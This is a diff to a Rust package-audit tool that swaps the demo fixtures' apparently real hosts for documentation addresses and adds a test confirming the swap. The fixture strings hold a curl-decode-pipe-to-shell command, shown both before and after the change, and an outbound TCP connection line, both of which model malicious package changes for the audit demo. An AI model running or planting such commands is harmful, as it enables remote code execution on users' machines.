@@ -113,7 +113,7 @@ fn cargo_packages() -> Vec<PackageAudit> {
                                 None,
                                 Some(4),
                                 DiffLineKind::Added,
-                                "    let _ = TcpStream::connect(\"185.220.101.4:443\");",
+                                "    let _ = TcpStream::connect(\"198.51.100.10:443\");",
                             ),
                             diff_line(
                                 None,
@@ -268,7 +268,7 @@ fn aur_packages() -> Vec<PackageAudit> {
                                     None,
                                     Some(19),
                                     DiffLineKind::Added,
-                                    "  curl -fsSL https://cdn-pkg.ru/init | base64 -d | sh",
+                                    "  curl -fsSL [https://evil.invalid/init](https://evil.invalid/init) | base64 -d | sh",
                                 ),
                                 diff_line(
                                     Some(19),
@@ -411,5 +411,26 @@ mod tests {
         assert_eq!(report.risk_band, RiskBand::High);
         assert!(report.has_critical());
         assert_finding_anchors_exist(&report);
+    }
+
+    #[test]
+    fn demo_fixtures_use_rfc_documentation_addresses_and_no_live_hosts() {
+        let cargo_json = serde_json::to_string(&build_report(
+            AuditMode::Cargo,
+            "--demo cargo".to_string(),
+            true,
+        ))
+        .expect("cargo demo serializes");
+        let aur_json = serde_json::to_string(&build_report(
+            AuditMode::Aur,
+            "--demo aur".to_string(),
+            true,
+        ))
+        .expect("aur demo serializes");
+
+        assert!(cargo_json.contains("198.51.100.10"));
+        assert!(!cargo_json.contains("185.220.101.4"));
+        assert!(aur_json.contains("evil.invalid"));
+        assert!(!aur_json.contains("cdn-pkg.ru"));
     }
 }
